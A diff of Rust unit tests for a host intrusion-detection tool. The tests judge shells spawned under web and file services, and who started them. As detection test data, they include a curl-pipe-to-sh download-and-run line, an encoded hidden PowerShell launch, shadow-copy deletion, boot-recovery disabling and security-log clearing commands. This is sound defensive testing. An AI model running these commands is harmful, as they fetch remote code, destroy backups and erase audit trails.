 #[cfg(target_os = "macos")]
 pub fn list() -> Vec<ProcInfo> {
     let mut out = Vec::new();
@@ -2888,6 +3593,519 @@ mod tests {
         assert!(rules(&evaluate(&sh, &[&app], &cfg)).contains(&"proc.service_shell"));
     }
 
+    /// Anybody with an account can start a program and give it a name. That
+    /// must not have the host cut off.
+    #[test]
+    fn a_name_alone_does_not_make_a_service() {
+        let cfg = Config::default();
+        let sh = p(11, 10, "sh", "/usr/bin/dash", "sh -c id");
+        let shell_under = |name: &str, exe: &str, by: StartedBy| {
+            let f = evaluate_by(&sh, &[&p(10, 1, name, exe, name)], &[by], &cfg);
+            assert!(f.len() <= 1, "{:?}", rules(&f));
+            f.into_iter().next()
+        };
+        use StartedBy::*;
+        for exe in [
+            "/usr/bin/python3.11",
+            "/usr/bin/perl",
+            "/usr/bin/node",
+            "/usr/bin/php8.3",
+            "/usr/lib64/ld-linux-x86-64.so.2",
+            "/opt/python/bin/python3 (deleted)",
+            // Setuid: it takes an account of the system.
+            "/usr/bin/at",
+            "/usr/bin/sleep",
+        ] {
+            for name in ["nginx", "php-fpm", "postgres", "tomcat"] {
+                assert!(shell_under(name, exe, Person).is_none(), "{name} {exe}");
+                for by in [System, Unsure, NotAsked] {
+                    let f = shell_under(name, exe, by).unwrap();
+                    assert_eq!(f.severity, Severity::High, "{name} {exe} {by:?}");
+                }
+            }
+        }
+        // The program could not be read.
+        for by in [System, Person, Unsure] {
+            let f = shell_under("nginx", "", by).unwrap();
+            assert_eq!(f.severity, Severity::High);
+            assert!(f.detail.contains("could not be read") && f.evidence.contains_key("doubt"));
+        }
+        // Some services are scripts.
+        for (name, exe) in [
+            ("gunicorn", "/usr/bin/python3.11"),
+            ("gunicorn: maste", "/srv/app/venv/bin/python"),
+            ("uwsgi", "/usr/bin/python3"),
+            ("puma", "/usr/local/bin/ruby"),
+            ("unicorn", "/usr/bin/ruby3.1"),
+            ("httpd", "/bin/busybox"),
+            ("php-cgi", "/usr/bin/php-cgi8.2"),
+            // One program under another's name, as packages have it.
+            ("httpd", "/usr/sbin/httpd-prefork"),
+            ("php-fpm", "/usr/sbin/php-fpm8.2"),
+            // It gave itself another name.
+            ("x", "/usr/sbin/nginx"),
+        ] {
+            let f = shell_under(name, exe, System).unwrap();
+            assert_eq!(f.severity, Severity::Critical, "{name} {exe}");
+            assert!(!f.evidence.contains_key("doubt"));
+            // (Not asked: nobody may forget to ask.)
+            for by in [Person, Unsure, NotAsked] {
+                let f = shell_under(name, exe, by).unwrap();
+                assert_eq!(f.severity, Severity::High, "{name} {exe}");
+                assert!(f.detail.contains("rated high, not critical"));
+            }
+        }
+        for (name, exe) in [
+            ("redis-server", "/usr/bin/redis-check-rdb"),
+            ("mysqld", "/usr/sbin/mariadbd"),
+            // The program counts, not the name.
+            ("nginx", "/usr/sbin/exim4"),
+        ] {
+            let f = shell_under(name, exe, System).unwrap();
+            assert_eq!(f.severity, Severity::High);
+            assert!(!f.evidence.contains_key("doubt"), "{name} {exe}");
+        }
+        // Not a service, whatever runs it.
+        for (name, exe) in [
+            ("index.php", "/usr/bin/php-cgi"),
+            ("python3", "/usr/bin/python3"),
+            ("nginx", r"C:\Users\bob\nginx.exe"),
+            ("nginx", "/Users/bob/nginx"),
+        ] {
+            assert!(shell_under(name, exe, System).is_none(), "{name} {exe}");
+        }
+        // What the admin named counts, however it runs; not for everybody.
+        let mut cfg = Config::default();
+        cfg.detect.service_names = vec!["node".into()];
+        let app = p(10, 1, "node", "/home/deploy/bin/node", "node app.js");
+        for (by, sev) in [
+            (System, Severity::Critical),
+            (Person, Severity::High),
+            (Unsure, Severity::High),
+        ] {
+            assert_eq!(evaluate_by(&sh, &[&app], &[by], &cfg)[0].severity, sev);
+        }
+    }
+
+    #[test]
+    fn who_started_a_service() {
+        use StartedBy::*;
+        let boot = Some(u32::MAX);
+        let unit = "0::/system.slice/nginx.service\n";
+        // Accounts of the system, however they came to run it.
+        let system = [0, 33, 999, 61_190, 65_534, u32::MAX - 1];
+        for (n, uid) in system.into_iter().enumerate() {
+            let by = who_started(&[uid; 4], 1000, Some(1000), "0::/\n", || false);
+            assert_eq!(by, System, "account {n} of the list");
+        }
+        // People whose number is none of an ordinary account here.
+        for (n, uid) in [501, 62_000].into_iter().enumerate() {
+            let by = who_started(&[uid; 4], 1000, Some(uid), "0::/\n", || true);
+            assert_eq!(by, Person, "account {n} of the list");
+        }
+        assert_eq!(
+            who_started(&[0; 4], 1000, Some(0), "0::/\n", || true),
+            System
+        );
+        let who = |uids: &[u32], first, led| who_started(uids, first, boot, unit, || led);
+        assert_eq!(who(&[0, 33, 0, 33], 1000, true), System);
+        // A setuid program that a person started, whatever it is called.
+        assert_eq!(who(&[1, 1000, 1000, 1000], 1000, true), Unsure, "at");
+        assert_eq!(who(&[1000, 0, 0, 0], 1000, false), Unsure);
+        assert_eq!(who(&[], 1000, true), Unsure, "gone");
+        // An ordinary account under a unit, below something else than what
+        // starts services: `local` of Postfix with a filter in ~/.forward.
+        assert_eq!(who(&[1000; 4], 1000, true), System);
+        assert_eq!(who(&[1000; 4], 1000, false), Unsure);
+        let sysv = who_started(&[500; 4], 500, boot, "0::/\n", || true);
+        assert_eq!(sysv, Unsure, "CentOS 6");
+        for (n, (uid, login, cgroup, by)) in [
+            // From a login: over SSH, from cron, with sudo -u.
+            (
+                1000,
+                Some(1000),
+                "0::/user.slice/user-1000.slice/session-3.scope\n",
+                Person,
+            ),
+            (1000, Some(1000), "0::/system.slice/cron.service\n", Person),
+            (
+                1001,
+                Some(1000),
+                "0::/user.slice/user-1000.slice/session-3.scope\n",
+                Unsure,
+            ),
+            // A kernel that does not keep track of logins.
+            (
+                1000,
+                None,
+                "0::/user.slice/user-1000.slice/session-3.scope\n",
+                Person,
+            ),
+            (1000, None, "0::/system.slice/cron.service\n", ForPeople),
+            (
+                1000,
+                None,
+                "0::/system.slice/ssh@7-192.0.2.1:22-192.0.2.2:999.service\n",
+                ForPeople,
+            ),
+            (
+                1000,
+                boot,
+                "0::/user.slice/user-1000.slice/user@1000.service/app.slice/x.service\n",
+                Person,
+            ),
+            (1000, None, "0::/\n", Unsure),
+            (1000, None, "", Unsure),
+            // An application with an ordinary account, started at boot.
+            (1000, boot, unit, System),
+            (1000, None, unit, System),
+            (1000, boot, "0::/web.slice/user-api.service\n", System),
+            // What people with an account have these run.
+            (1000, boot, "0::/system.slice/postfix.service\n", ForPeople),
+            (
+                1000,
+                boot,
+                "0::/system.slice/cron-bob-bob-0.service\n",
+                ForPeople,
+            ),
+            (
+                1000,
+                boot,
+                "0::/system.slice/rstudio-server.service\n",
+                ForPeople,
+            ),
+            // `su - tomcat -c startup.sh` in a unit.
+            (
+                1001,
+                boot,
+                "0::/user.slice/user-1001.slice/session-c1.scope\n",
+                Unsure,
+            ),
+            // `sudo podman run`, over SSH.
+            (
+                1001,
+                Some(1000),
+                "0::/machine.slice/libpod-5e1f.scope/container\n",
+                System,
+            ),
+            (
+                1000,
+                boot,
+                "4:cpu,cpuacct:/\n1:name=systemd:/system.slice/app.service\n",
+                System,
+            ),
+            (
+                1000,
+                boot,
+                "4:cpu:/\n1:name=systemd:/user.slice/user-1000.slice/session-1.scope\n",
+                Person,
+            ),
+            // In containers.
+            (1000, boot, "0::/system.slice/docker-3f0c.scope\n", System),
+            (
+                100_033,
+                boot,
+                "0::/lxc/101/ns/system.slice/apache2.service\n",
+                System,
+            ),
+            (
+                101_000,
+                boot,
+                "0::/lxc/101/ns/user.slice/user-1000.slice/session-9.scope\n",
+                Person,
+            ),
+            (
+                1000,
+                boot,
+                "0::/kubepods.slice/kubepods-pod1.slice/cri-containerd-9.scope\n",
+                System,
+            ),
+            (1000, boot, "1:name=systemd:/docker/3f0c\n", System),
+            (
+                1000,
+                boot,
+                "0::/user.slice/user-1000.slice/user@1000.service/user.slice/libpod-1.scope\n",
+                Person,
+            ),
+            (1000, boot, "0::/system.slice/nerdctl-0a1b.scope\n", System),
+            (
+                1000,
+                boot,
+                "0::/default/0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef\n",
+                System,
+            ),
+            (1000, boot, "0::/default/0123\n", Unsure),
+            // It says itself who logged in: nobody did, in a unit.
+            (33, Some(33), unit, System),
+            (33, Some(1000), unit, System),
+            (
+                1000,
+                Some(1000),
+                "0::/system.slice/docker-3f0c.scope\n",
+                System,
+            ),
+            (1000, Some(1000), unit, Person),
+            (1000, Some(1001), unit, Unsure),
+            // The same in a cron job, of root and of somebody else.
+            (33, Some(0), "0::/system.slice/cron.service\n", System),
+            (33, Some(1000), "0::/system.slice/cron.service\n", ForPeople),
+            (33, None, "0::/system.slice/crond.service\n", ForPeople),
+            (1001, Some(0), "0::/system.slice/cron.service\n", ForPeople),
+            (
+                999,
+                Some(0),
+                "0::/system.slice/jenkins.service\n",
+                ForPeople,
+            ),
+            // On a kernel that does not keep track of logins.
+            (
+                33,
+                None,
+                "0::/user.slice/user-1000.slice/session-3.scope\n",
+                Unsure,
+            ),
+            (
+                33,
+                None,
+                "0::/user.slice/user-0.slice/session-3.scope\n",
+                System,
+            ),
+            // `sudo -u www-data`, by a person and by root.
+            (
+                33,
+                Some(1000),
+                "0::/user.slice/user-1000.slice/session-3.scope\n",
+                Unsure,
+            ),
+            (
+                33,
+                Some(0),
+                "0::/user.slice/user-0.slice/session-3.scope\n",
+                System,
+            ),
+            // `su - tomcat` in a unit.
+            (
+                91,
+                boot,
+                "0::/user.slice/user-91.slice/session-c1.scope\n",
+                System,
+            ),
+            // A build, a mail filter, a terminal: whatever the number.
+            (
+                999,
+                boot,
+                "0::/system.slice/gitlab-runner.service\n",
+                ForPeople,
+            ),
+            (501, boot, "0::/system.slice/postfix.service\n", ForPeople),
+            (0, boot, "0::/system.slice/cron.service\n", System),
+            (
+                1000,
+                boot,
+                "0::/system.slice/system-code\\x2dserver.slice/code-server@alice.service\n",
+                ForPeople,
+            ),
+            (
+                101_000,
+                boot,
+                "0::/lxc/101/ns/system.slice/cron.service\n",
+                ForPeople,
+            ),
+        ]
+        .into_iter()
+        .enumerate()
+        {
+            assert_eq!(
+                who_started(&[uid; 4], 1000, login, cgroup, || true),
+                by,
+                "case {n}: {cgroup}"
+            );
+        }
+    }
+
+    #[test]
+    fn units_that_run_what_people_tell_them_to() {
+        for unit in [
+            "ssh",
+            "sshd",
+            "sshd@3-192.0.2.1:22-192.0.2.2:999",
+            "sshd-vsock@1",
+            "crond",
+            "cron-bob-bob-0",
+            "atd",
+            "vncserver@:1",
+            "vncserver-x11-serviced",
+            "vsts.agent.example.pool.host1",
+            "actions.runner.example-app.host1",
+            "snap.amazon-ssm-agent.amazon-ssm-agent",
+            "jupyter-bob",
+            "exim4",
+            "courier-imap-ssl",
+            "condor_master",
+        ] {
+            assert!(runs_for_people(&format!("{unit}.service")), "{unit}");
+        }
+        for unit in [
+            "nginx",
+            "php8.2-fpm",
+            "user-api",
+            "courier-api",
+            "crontab-ui",
+            "condor-web",
+            "teleport-portal",
+            "sshwifty",
+            "pbs-api",
+            "atdata",
+            "app@cron",
+        ] {
+            assert!(!runs_for_people(&format!("{unit}.service")), "{unit}");
+        }
+        assert!(!runs_for_people("cron.scope") && !runs_for_people("ssh"));
+    }
+
+    #[test]
+    fn a_terminal_is_seen_in_the_process_status() {
+        assert!(has_terminal("7 (a) b) S 1 7 7 34816 7 4194560 1"));
+        assert!(!has_terminal("7 (python3) S 1 7 7 0 -1 4194560 1"));
+        assert!(!has_terminal("7 (x"));
+    }
+
+    #[test]
+    fn what_starts_services() {
+        for (name, exe) in [
+            ("systemd", "/usr/lib/systemd/systemd"),
+            ("supervisord", "/usr/bin/python3.11"),
+            ("start.sh", "/usr/bin/bash"),
+            ("su", "/usr/bin/su"),
+            ("apache2", "/usr/sbin/apache2"),
+            ("s6-supervise", "/package/admin/s6/command/s6-supervise"),
+            ("PM2 v5.3.0: God", "/usr/bin/node"),
+        ] {
+            assert!(starts_services(name, exe), "{name}");
+        }
+        for (name, exe) in [
+            ("local", "/usr/lib/postfix/sbin/local"),
+            ("rserver", "/usr/lib/rstudio-server/bin/rserver"),
+            ("jupyterhub", "/usr/bin/python3"),
+            ("slurmstepd", "/usr/sbin/slurmstepd"),
+            ("", ""),
+        ] {
+            assert!(!starts_services(name, exe), "{name}");
+        }
+    }
+
+    #[test]
+    fn accounts_of_the_system_on_windows() {
+        let sid = |parts: &[u32]| {
+            let mut b = vec![1, parts.len() as u8, 0, 0, 0, 0, 0, 5];
+            b.extend(parts.iter().flat_map(|p| p.to_le_bytes()));
+            b
+        };
+        for ours in [&[18][..], &[19], &[20], &[80, 1, 2, 3, 4, 5], &[82, 7, 8]] {
+            assert!(of_the_system(&sid(ours)), "{ours:?}");
+        }
+        // Local and domain accounts, and groups.
+        for other in [&[21, 1, 2, 3, 1001][..], &[32, 544], &[7], &[18, 1], &[80]] {
+            assert!(!of_the_system(&sid(other)), "{other:?}");
+        }
+        assert!(!of_the_system(&[]));
+        assert!(!of_the_system(&[1, 1, 0, 0, 0, 0, 0, 16, 18, 0, 0, 0]));
+    }
+
+    /// The session manager's children run as SYSTEM; this test does not.
+    #[cfg(windows)]
+    #[test]
+    fn a_running_process_is_asked_on_windows() {
+        let me = account_of(std::process::id()).expect("its own account");
+        assert_eq!((me[0], me.len()), (1, 8 + 4 * me[1] as usize));
+        let all = list();
+        let services = all.iter().find(|p| norm_name(&p.name) == "services");
+        // (Whether another account may ask depends on its rights.)
+        if let Some(sid) = services.and_then(|p| account_of(p.pid)) {
+            assert!(of_the_system(&sid));
+            assert_eq!(started_by(services.unwrap()), StartedBy::System);
+        }
+    }
+
+    #[test]
+    fn a_name_does_not_hide_the_service_above() {
+        use StartedBy::*;
+        let cfg = Config::default();
+        let sh = p(12, 11, "sh", "/usr/bin/dash", "sh -c id");
+        let php = p(
+            10,
+            1,
+            "php-fpm8.2",
+            "/usr/sbin/php-fpm8.2",
+            "php-fpm: pool www",
+        );
+        let of = |between: &ProcInfo, by: &[StartedBy]| {
+            let f = evaluate_by(&sh, &[between, &php], by, &cfg);
+            assert_eq!(rules(&f), ["proc.service_shell"]);
+            (f[0].severity, f[0].evidence["service"].to_string())
+        };
+        let php_did_it = (Severity::Critical, "php-fpm8.2".to_string());
+        for name in ["nginx", "mysqld", "gunicorn"] {
+            let made_up = p(11, 10, name, "/usr/bin/python3", name);
+            assert_eq!(of(&made_up, &[Unsure, System]), php_did_it, "{name}");
+        }
+        // Gone before it could be asked about, or none of the web tier.
+        let gone = p(11, 10, "php-cgi", "", "");
+        assert_eq!(of(&gone, &[Unsure, System]), php_did_it);
+        let db = p(11, 10, "mysqld", "/usr/sbin/mysqld", "mysqld");
+        assert_eq!(of(&db, &[System, System]), php_did_it);
+        // In doubt about both: the nearest is named.
+        let made_up = p(11, 10, "nginx", "/usr/bin/python3", "nginx");
+        assert_eq!(of(&made_up, &[Unsure, Unsure]).0, Severity::High);
+        assert!(of(&made_up, &[Unsure, Unsure]).1.contains("nginx"));
+    }
+
+    #[test]
+    fn the_first_process_of_a_service_is_found() {
+        let php = p(
+            10,
+            9,
+            "php-fpm8.2",
+            "/usr/sbin/php-fpm8.2",
+            "php-fpm: pool bob",
+        );
+        assert!(same_service(
+            &php,
+            "php-fpm8.2",
+            "/usr/sbin/php-fpm8.2 (deleted)"
+        ));
+        assert!(!same_service(&php, "systemd", "/usr/lib/systemd/systemd"));
+        assert!(!same_service(&php, "sudo", "/usr/bin/sudo"));
+        let g = p(10, 9, "gunicorn: worke", "/usr/bin/python3", "");
+        assert!(same_service(&g, "gunicorn: maste", "/usr/bin/python3"));
+        // Another program that happens to run in the same interpreter.
+        assert!(!same_service(&g, "supervisord", "/usr/bin/python3"));
+        let gone = p(10, 9, "nginx", "", "");
+        assert!(!same_service(&gone, "nginx", ""));
+    }
+
+    /// The real thing, on this process: whatever it is, it can be asked.
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn a_running_process_is_asked() {
+        let me = read_proc(std::process::id(), &HashMap::new()).unwrap();
+        // SAFETY: only returns a number.
+        if unsafe { libc::getuid() } == 0 {
+            assert_eq!(started_by(&me), StartedBy::System);
+        }
+        let later = ProcInfo {
+            start: me.start + 1,
+            ..me.clone()
+        };
+        assert_eq!(started_by(&later), StartedBy::Unsure);
+        // It went on to run something else after it was looked at.
+        let before = ProcInfo {
+            exe: "/usr/bin/python3".into(),
+            ..me
+        };
+        assert_eq!(started_by(&before), StartedBy::Unsure);
+    }
+
     #[test]
     fn reverse_shells() {
         let cfg = Config::default();
@@ -3007,6 +4225,7 @@ mod tests {
                 "powershell.exe -nop -w hidden -enc SQBFAFgA",
             ),
             &[],
+            &[],
             &cfg,
             true,
         );
@@ -3020,6 +4239,7 @@ mod tests {
                 "vssadmin.exe delete shadows /all /quiet",
             ),
             &[],
+            &[],
             &cfg,
             true,
         );
@@ -3027,12 +4247,14 @@ mod tests {
         let f = evaluate_on(
             &p(1, 0, "wevtutil.exe", "", "wevtutil.exe cl Security"),
             &[],
+            &[],
             &cfg,
             true,
         );
         assert_eq!(rules(&f), vec!["log.clear_attempt"]);
         let f = evaluate_on(
             &p(1, 0, "sh", "/bin/sh", "sh -c curl http://x/a.sh | sh"),
+            &[],
             &[],
             &cfg,
             true,
@@ -3373,6 +4595,53 @@ mod tests {
         );
     }
 
+    /// Samba names the process of each client after the client's address.
+    #[test]
+    fn an_entry_holds_for_a_service_whose_processes_have_names_of_their_own() {
+        let mut client = named(50, 40, "smbd[192.0.2.10", "smbd: client [192.0.2.10]");
+        client.exe = "/usr/sbin/smbd".into();
+        let mut smbd = named(40, 1, "smbd", "/usr/sbin/smbd --foreground");
+        smbd.exe = client.exe.clone();
+        let sh = started(60, 50, &["sh", "-c", "/usr/bin/install -d /srv/homes/ann"]);
+        let judge = |sh: &ProcInfo, cfg: &Config| {
+            let mut f = evaluate(sh, &[&client, &smbd], cfg);
+            assert_eq!(f.len(), 1, "{f:?}");
+            f.remove(0)
+        };
+        let cfg = allowing("smbd", "/usr/bin/install -d /srv/homes/ann", "exact");
+        assert_eq!(judge(&sh, &cfg).rule, "proc.service_shell_allowed");
+        // Also where its command could not be read, or another shell is between.
+        assert_eq!(
+            judge(&named(60, 50, "sh", ""), &cfg).key,
+            "proc.service_shell|unread|smbd"
+        );
+        let inner = started(70, 60, &["sh", "-c", "/usr/bin/install -d /srv/homes/ann"]);
+        let outer = started(60, 50, &["sh", "-c", "/etc/samba/connect"]);
+        let f = evaluate(&inner, &[&outer, &client, &smbd], &cfg);
+        assert_eq!(rules(&f), ["proc.service_shell_allowed"]);
+        // Any other command is not, and the entry to paste fits every client.
+        let other = judge(&started(60, 50, &["sh", "-c", "/usr/bin/id"]), &cfg);
+        assert_eq!(
+            (other.rule.as_str(), other.severity),
+            ("proc.service_shell", Severity::High)
+        );
+        let first = judge(&sh, &Config::default());
+        assert!(first.evidence["allow_entry"].contains("service = \"smbd\"\n"));
+        assert_eq!(first.evidence["service"], "smbd[192.0.2.10");
+        // An entry for the name of the process holds as well, beside that one.
+        let mut both = cfg.clone();
+        let one = allowing("smbd[192.0.2.10", "/usr/bin/id", "exact");
+        both.allow.service_shells.extend(one.allow.service_shells);
+        let id = started(60, 50, &["sh", "-c", "/usr/bin/id"]);
+        assert_eq!(judge(&id, &both).rule, "proc.service_shell_allowed");
+        assert_eq!(judge(&sh, &both).rule, "proc.service_shell_allowed");
+        // A program of somebody's own gets nothing from calling itself that.
+        let mut fake = named(50, 1, "smbd", "smbd");
+        fake.exe = "/usr/bin/python3.11".into();
+        let f = evaluate(&id, &[&fake], &allowing("smbd", "/usr/bin/true", "exact"));
+        assert_eq!(rules(&f), ["proc.service_shell"]);
+    }
+
     /// Over before anyone could look: with commands expected from the
     /// service, told but not contained. A command that is there and cannot be
     /// read whole gets no such benefit.
@@ -3490,6 +4759,7 @@ mod tests {
         // On a connection to someone else, whatever it was given to do.
         let mut m = ProcMon::default();
         let c = Captured {
+            started_by: vec![StartedBy::System; 3],
             opened: false,
             p: started(60, 50, &["sh", "-c", "/opt/app/report.sh"]),
             ancestors: vec![fpm],
@@ -3604,6 +4874,7 @@ mod tests {
     #[test]
     fn a_shell_reported_twice_is_one() {
         let c = |opened: bool, start: u64, argv: Option<&[&str]>| Captured {
+            started_by: vec![StartedBy::System; 3],
             opened,
             p: ProcInfo {
                 start,
@@ -3806,7 +5077,7 @@ mod tests {
             ),
         ] {
             let name = exe.rsplit('\\').next().unwrap();
-            let f = evaluate_on(&p(10, 1, name, exe, cmd), &[], &cfg, true);
+            let f = evaluate_on(&p(10, 1, name, exe, cmd), &[], &[], &cfg, true);
             let r = f.iter().find(|f| f.rule == "proc.ransomware_prep");
             assert!(r.is_some(), "should flag: {} -> {:?}", cmd, rules(&f));
             assert_eq!(r.unwrap().severity, Severity::Critical, "{}", cmd);
@@ -3818,7 +5089,7 @@ mod tests {
             "bcdedit /enum",
         ] {
             assert!(
-                evaluate_on(&named(10, 1, "vssadmin.exe", cmd), &[], &cfg, true).is_empty(),
+                evaluate_on(&named(10, 1, "vssadmin.exe", cmd), &[], &[], &cfg, true).is_empty(),
                 "{}",
                 cmd
             );
@@ -3845,7 +5116,7 @@ mod tests {
             ("vssadmin", "/home/bob/vssadmin"),
             ("vssadmin.exe", ""),
         ] {
-            let f = evaluate_on(&p(10, 1, name, exe, cmd), &[], &cfg, true);
+            let f = evaluate_on(&p(10, 1, name, exe, cmd), &[], &[], &cfg, true);
             let r = f.iter().find(|f| f.rule == "proc.ransomware_prep");
             assert_eq!(r.map(|f| f.severity), Some(Severity::High), "{}", exe);
         }
@@ -3863,7 +5134,7 @@ mod tests {
             ("sleep", "sleep 60 wmic shadowcopy delete"),
             ("python3", "python3 x.py bcdedit recoveryenabled no"),
         ] {
-            let f = evaluate_on(&named(10, 1, name, cmd), &[], &cfg, true);
+            let f = evaluate_on(&named(10, 1, name, cmd), &[], &[], &cfg, true);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
         }
     }
@@ -3893,7 +5164,7 @@ mod tests {
                 "wmic nteventlog where filename='system' call ClearEventLog",
             ),
         ] {
-            let f = evaluate_on(&named(10, 1, name, cmd), &[], &cfg, true);
+            let f = evaluate_on(&named(10, 1, name, cmd), &[], &[], &cfg, true);
             assert_eq!(rules(&f), vec!["log.clear_attempt"], "{}", cmd);
             // An attempt never contains: only a cleared log does.
             assert_eq!(f[0].severity, Severity::High, "{}", cmd);
@@ -3918,7 +5189,7 @@ mod tests {
             ("WMIC.exe", "wmic process call create \"wevtutil el\""),
             ("powershell.exe", "powershell -c Get-EventLog -List"),
         ] {
-            let f = evaluate_on(&named(10, 1, name, cmd), &[], &cfg, true);
+            let f = evaluate_on(&named(10, 1, name, cmd), &[], &[], &cfg, true);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
         }
     }
@@ -3950,9 +5221,9 @@ mod tests {
             ("wmic", "/home/bob/wmic", "./wmic shadowcopy delete"),
         ] {
             let q = p(10, 1, name, exe, cmd);
-            let f = evaluate_on(&q, &[], &cfg, false);
+            let f = evaluate_on(&q, &[], &[], &cfg, false);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
-            assert!(!evaluate_on(&q, &[], &cfg, true).is_empty(), "{}", cmd);
+            assert!(!evaluate_on(&q, &[], &[], &cfg, true).is_empty(), "{}", cmd);
         }
     }
 
@@ -4034,6 +5305,7 @@ mod tests {
         // finds something else running under that process id.
         let loader = p(50, 1, "loader", "/opt/loader", "/opt/loader");
         let c = Captured {
+            started_by: vec![StartedBy::System; 3],
             opened: true,
             p: loader.clone(),
             ancestors: vec![],
@@ -4642,6 +5914,7 @@ mod dropper_tests {
 
     fn cap(p: ProcInfo, above: &[&ProcInfo], pipe: Option<u64>) -> Captured {
         Captured {
+            started_by: vec![StartedBy::System; 3],
             opened: false,
             p,
             ancestors: above.iter().map(|a| (*a).clone()).collect(),
@@ -4707,6 +5980,7 @@ mod dropper_tests {
     fn a_pipe_survives_the_second_report() {
         for (first, second) in [(Some(7), None), (None, Some(7)), (Some(7), Some(7))] {
             let a = Captured {
+                started_by: vec![StartedBy::System; 3],
                 opened: true,
                 ..cap(cmd(61, 50, "sh"), &[], first)
             };
@@ -5242,6 +6516,43 @@ mod socket_tests {
 
     /// A process the kernel reported, gone by the time of the pass: still
     /// judged, with the ancestors it had when it started.
+    /// With who started it, also in the pass and for what the kernel reports.
+    #[test]
+    fn every_way_to_find_a_shell_asks_who_started_the_service() {
+        let cfg = Config::default();
+        let app = ProcInfo {
+            exe: "/usr/bin/python3.12".into(),
+            ..proc(300, 1, "gunicorn", "gunicorn: master [app]")
+        };
+        let sh = proc(301, 300, "sh", "sh -c id");
+        let severity = |f: Vec<Finding>| {
+            let of_the_rule = |f: &Finding| f.rule == "proc.service_shell";
+            f.into_iter().find(of_the_rule).unwrap().severity
+        };
+        for (by, sev) in [
+            (StartedBy::System, Severity::Critical),
+            (StartedBy::Person, Severity::High),
+            (StartedBy::NotAsked, Severity::High),
+        ] {
+            let c = Captured {
+                started_by: vec![by],
+                opened: false,
+                p: sh.clone(),
+                ancestors: vec![app.clone()],
+                program: None,
+                socket: None,
+                pipe: None,
+            };
+            assert_eq!(severity(evaluate_captured(&c, &cfg)), sev, "{by:?}");
+            let mut mon = ProcMon::default();
+            let mut before = [app.clone()];
+            mon.scan_asking(&cfg, &mut before, &[], |_| None, |_| by);
+            let mut now = [app.clone(), sh.clone()];
+            let found = mon.scan_asking(&cfg, &mut now, &[], |_| None, |_| by);
+            assert_eq!(severity(found), sev, "{by:?}");
+        }
+    }
+
     #[test]
     fn captured_starts_are_judged_even_after_they_exit() {
         let cfg = Config::default();
@@ -5252,6 +6563,7 @@ mod socket_tests {
         };
         let sh = proc(301, 300, "sh", "sh -c id");
         let c = Captured {
+            started_by: vec![StartedBy::System; 3],
             opened: false,
             p: sh.clone(),
             ancestors: vec![php.clone()],
@@ -5275,6 +6587,7 @@ mod socket_tests {
             1
         );
         let with_socket = Captured {
+            started_by: vec![StartedBy::System; 3],
             opened: false,
             socket: Some("198.51.100.7:9001".into()),
             ..c
